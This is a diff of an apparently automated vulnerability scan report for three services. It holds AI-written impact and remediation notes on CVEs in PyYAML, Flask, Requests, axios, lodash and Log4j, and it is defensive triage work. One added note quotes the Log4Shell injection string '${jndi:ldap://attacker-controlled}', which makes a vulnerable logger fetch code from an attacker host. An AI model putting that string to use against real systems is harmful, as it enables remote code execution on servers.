@@ -1,5 +1,5 @@
 # Latest scan
-Run at 2026-12-31 09:43 UTC
+Run at 2027-01-01 10:01 UTC
 
 | Application | Dependencies | Findings | P1 | P2 | P3 | P4 | KEV | Notification |
 |---|---|---|---|---|---|---|---|---|
@@ -12,7 +12,7 @@ Run at 2026-12-31 09:43 UTC
 ## Security risk report: payments-api
 **Owner:** HellraiserOne | **Criticality:** critical | **Internet facing:** yes
 
-The payments-api service processes card payments and is internet‑facing, making it a high‑value target. Three vulnerable third‑party libraries (PyYAML 5.3.1, Flask 1.0, Requests 2.19.0) are in use. Each has a known CVE that could allow remote code execution, session hijacking, or credential leakage. Upgrading to the versions specified in the upgrade plan (PyYAML 5.4, Flask 3.1.3, Requests 2.33.0) eliminates the vulnerable code paths and adds further hardening. Additional mitigations include using safe YAML loaders, configuring caching proxies to not store Set‑Cookie headers, avoiding permanent sessions unless needed, and enforcing HTTPS‑only redirects.
+The payments‑api is a critical, internet‑facing service that processes card payments. Three out‑of‑date third‑party libraries (pyyaml, flask, requests) contain known vulnerabilities that could lead to remote code execution, session hijacking, or credential leakage. Immediate upgrades to the fixed versions in the upgrade plan are required, along with deployment‑level mitigations for Flask session handling and HTTPS redirects.
 
 | Priority | Score | Vulnerability | Package | CVSS | EPSS | Actively exploited | Fixed in | Fix within |
 |---|---|---|---|---|---|---|---|---|
@@ -34,14 +34,14 @@ Calculated from all findings, not only the ones researched.
 
 ### Agent research notes
 **CVE-2020-14343**
-- Impact: If the API deserialises untrusted YAML with yaml.full_load() or FullLoader, an attacker can craft malicious YAML that triggers the python/object/new constructor, achieving arbitrary code execution on the server and full compromise of the payments service.
-- Remediation: Upgrade PyYAML to version 5.4 (or later) and ensure only safe loaders (yaml.safe_load) are used for any untrusted input.
+- Impact: If the application parses untrusted YAML with full_load or FullLoader, an attacker can supply crafted YAML that triggers the python/object/new constructor, achieving remote code execution on the server and full control over payment processing.
+- Remediation: Upgrade pyyaml to version 5.4 and ensure only safe YAML loaders (e.g., yaml.safe_load) are used.
 **CVE-2023-30861**
-- Impact: When hosted behind a caching proxy that does not strip cookies and session.permanent=True is set, the proxy may cache a response containing a Set‑Cookie header. Subsequent users could receive another user's session cookie, enabling session hijacking and unauthorized access to payment functions.
-- Remediation: Upgrade Flask to version 3.1.3 and configure the front‑end caching proxy to disable caching of responses that set cookies or to strip Set‑Cookie headers. Consider disabling permanent sessions unless required.
+- Impact: When hosted behind a caching proxy that does not strip cookies and the app sets session.permanent=True, the proxy may cache Set-Cookie headers, causing other users to receive another user's session cookie and enabling session hijacking of payment operations.
+- Remediation: Upgrade Flask to at least 2.2.5 (plan upgrades to 3.1.3) and configure the proxy to respect Vary: Cookie or disable caching of authenticated responses. Avoid permanent sessions for sensitive endpoints.
 **CVE-2018-18074**
-- Impact: Requests forwards Authorization headers to an http URL after following an https‑to‑http redirect on the same hostname. An attacker controlling the redirect can capture these credentials via network sniffing, leading to credential disclosure and potential abuse of downstream services.
-- Remediation: Upgrade Requests to version 2.33.0 (or any version >= 2.20.0) which stops forwarding credentials over insecure redirects. Verify that the application does not rely on this behavior and validate redirects.
+- Impact: During an HTTPS-to-HTTP redirect on the same hostname, the Authorization header is sent to the insecure endpoint, allowing network attackers to sniff credentials and potentially compromise downstream services or payment gateways.
+- Remediation: Upgrade requests to version 2.20.0 or newer (plan upgrades to 2.33.0). Enforce HTTPS‑only redirects and consider disabling automatic redirects for sensitive requests.
 
 _Analysis mode: AI research agent (openai/gpt-oss-120b). Priorities are calculated by fixed rules. Check AI-written notes against the linked advisory before acting._
 _Agent tool calls: get_advisory(CVE-2020-14343), get_advisory(CVE-2023-30861), get_advisory(CVE-2018-18074), submit_assessment()_
@@ -51,7 +51,7 @@ _Agent tool calls: get_advisory(CVE-2020-14343), get_advisory(CVE-2023-30861), g
 ## Security risk report: customer-portal
 **Owner:** HellraiserOne | **Criticality:** high | **Internet facing:** yes
 
-The customer-portal is a high‑criticality, internet‑facing service that handles customer sign‑ins. Three vulnerable dependencies were identified in the top findings: two issues in axios (CVE‑2026‑44492 and CVE‑2026‑44487) and one in lodash (CVE‑2021‑23337). All three have CVSS scores above 5 and could allow an attacker to bypass proxy restrictions or leak proxy credentials, potentially exposing internal services or authentication data. Upgrading the affected packages to the versions specified in the provided upgrade plan eliminates these vulnerabilities.
+The customer-portal is a high‑criticality, internet‑facing service that currently runs outdated versions of axios (0.21.0) and lodash (4.17.15). Three high‑impact findings were identified: two in axios (CVE-2026-44492 and CVE-2026-44487) and one in lodash (CVE-2021-23337). All of these vulnerabilities can be fully mitigated by upgrading the affected packages to the versions specified in the provided upgrade plan (axios 0.36.0, lodash 4.18.0). No additional fixes are required for express, which is already at a safe version.
 
 | Priority | Score | Vulnerability | Package | CVSS | EPSS | Actively exploited | Fixed in | Fix within |
 |---|---|---|---|---|---|---|---|---|
@@ -97,14 +97,14 @@ Calculated from all findings, not only the ones researched.
 
 ### Agent research notes
 **CVE-2026-44492**
-- Impact: If the portal uses axios to make outbound HTTP requests through a proxy and relies on the NO_PROXY environment variable to bypass the proxy for internal addresses, an attacker controlling the request URL could use an IPv4‑mapped IPv6 address to bypass the proxy. This would allow direct access to internal services (e.g., metadata endpoints) that should be blocked, leading to information disclosure or further exploitation.
-- Remediation: Upgrade axios to at least version 0.32.0 (the plan upgrades to 0.36.0, which includes the fix). Verify that the application’s proxy configuration and NO_PROXY handling work as expected after the upgrade.
-**CVE-2021-23337**
-- Impact: When lodash's template function is used with attacker‑controlled input, it can execute arbitrary system commands. In a portal that processes user‑provided templates (e.g., for email or UI rendering), an attacker could achieve command injection on the server, potentially compromising the host and stealing credentials.
-- Remediation: Upgrade lodash to version 4.17.21 or newer. The upgrade plan moves lodash to 4.18.0, which fully addresses this issue. Review any usage of lodash.template and ensure inputs are properly sanitized.
+- Impact: An attacker who can influence the NO_PROXY environment variable or control request URLs could bypass proxy restrictions by using IPv4‑mapped IPv6 addresses. This would allow internal‑only services to be accessed via the external proxy, potentially exposing sensitive internal APIs to the internet.
+- Remediation: Upgrade axios to at least version 0.32.0 (the fix is included in 0.36.0 per the upgrade plan). This adds proper normalization of IPv4‑mapped IPv6 addresses in shouldBypassProxy, preventing proxy bypass.
 **CVE-2026-44487**
-- Impact: During a proxy‑to‑direct redirect flow, axios may forward the Proxy‑Authorization header to the final origin server. An attacker controlling the redirect target could capture these proxy credentials, enabling them to reuse the proxy for further attacks or to bypass network controls.
-- Remediation: Upgrade axios to at least version 0.32.0 (plan upgrades to 0.36.0). After upgrading, test that redirects no longer leak the Proxy‑Authorization header.
+- Impact: When the portal makes outbound HTTP requests through an authenticated proxy, a malicious or compromised redirect target could receive the Proxy‑Authorization header. This leaks proxy credentials, enabling an attacker to reuse those credentials to access other internal resources via the same proxy.
+- Remediation: Upgrade axios to at least version 0.32.0 (upgrade to 0.36.0 as planned). The newer versions stop forwarding Proxy‑Authorization headers on redirects to non‑proxied origins.
+**CVE-2021-23337**
+- Impact: If the portal uses lodash's template function with attacker‑controlled input, a command‑injection chain can be triggered, allowing execution of arbitrary system commands on the server process. This could lead to full compromise of the host running the portal.
+- Remediation: Upgrade lodash to at least version 4.17.21 (upgrade to 4.18.0 as planned). The patched version removes the unsafe evaluation path in the template engine.
 
 _Analysis mode: AI research agent (openai/gpt-oss-120b). Priorities are calculated by fixed rules. Check AI-written notes against the linked advisory before acting._
 _Agent tool calls: get_advisory(CVE-2026-44492), get_advisory(CVE-2021-23337), get_advisory(CVE-2026-44487), submit_assessment()_
@@ -114,7 +114,7 @@ _Agent tool calls: get_advisory(CVE-2026-44492), get_advisory(CVE-2021-23337), g
 ## Security risk report: order-service
 **Owner:** HellraiserOne | **Criticality:** medium | **Internet facing:** no
 
-The internal Java order-service runs Log4j 2.14.1, exposing critical remote code execution and denial‑of‑service vulnerabilities (CVE‑2021‑44228, CVE‑2021‑45046, CVE‑2021‑45105). An attacker who can influence logged data could achieve full JVM compromise or crash the service. Upgrade Log4j‑core to 2.25.4 (and matching log4j‑api) to fully remediate.
+The internal order-service Java application runs Log4j 2.14.1, which is vulnerable to three high‑severity Log4j issues (CVE‑2021‑44228, CVE‑2021‑45046 and CVE‑2021‑45105). Even though the service is not internet‑facing, any attacker who can influence data that is logged can trigger remote code execution or denial‑of‑service. Upgrade Log4j‑core to 2.25.4 to fully remediate.
 
 | Priority | Score | Vulnerability | Package | CVSS | EPSS | Actively exploited | Fixed in | Fix within |
 |---|---|---|---|---|---|---|---|---|
@@ -134,14 +134,14 @@ Calculated from all findings, not only the ones researched.
 
 ### Agent research notes
 **CVE-2021-44228**
-- Impact: If an attacker can cause a crafted string to be logged (e.g., in order data or MDC), Log4j will perform a JNDI lookup to an attacker‑controlled LDAP server, leading to remote code execution on the host.
-- Remediation: Upgrade Log4j‑core to version 2.25.4 (or any version >= 2.16.0) which disables the vulnerable JNDI behavior.
+- Impact: If an attacker can cause the application to log a string they control, the JNDI lookup in Log4j will resolve the ${jndi:ldap://attacker-controlled} pattern and load remote code, leading to remote code execution with the privileges of the Java process.
+- Remediation: Upgrade Log4j‑core to version 2.25.4 (or any version >= 2.16.0 where JNDI lookups are disabled by default).
 **CVE-2021-45046**
-- Impact: In non‑default logging configurations using MDC or custom pattern layouts, an attacker can inject malicious JNDI lookups via MDC data, achieving remote code execution despite the earlier fix.
-- Remediation: Upgrade Log4j‑core to version 2.25.4 (>= 2.16.0) which fully closes the incomplete‑fix issue.
+- Impact: In non‑default Pattern Layout configurations using Thread Context Map lookups, an attacker who can control MDC values can craft a malicious ${jndi:…} payload that bypasses the partial fix, resulting in remote code execution.
+- Remediation: Upgrade Log4j‑core to version 2.25.4 (complete fix present in >= 2.16.0).
 **CVE-2021-45105**
-- Impact: An attacker controlling Thread Context Map values can supply a self‑referential lookup string that causes infinite recursion, resulting in a denial‑of‑service (crash or hang).
-- Remediation: Upgrade Log4j‑core to version 2.25.4 (>= 2.17.0) which includes the recursion guard fix.
+- Impact: An attacker controlling MDC data can supply a self‑referential lookup string that causes Log4j to recurse indefinitely, causing a denial‑of‑service (CPU and memory exhaustion).
+- Remediation: Upgrade Log4j‑core to version 2.25.4 (fixes recursion issue in >= 2.17.0).
 
 _Analysis mode: AI research agent (openai/gpt-oss-120b). Priorities are calculated by fixed rules. Check AI-written notes against the linked advisory before acting._
 _Agent tool calls: get_advisory(CVE-2021-44228), get_advisory(CVE-2021-45046), get_advisory(CVE-2021-45105), submit_assessment()_
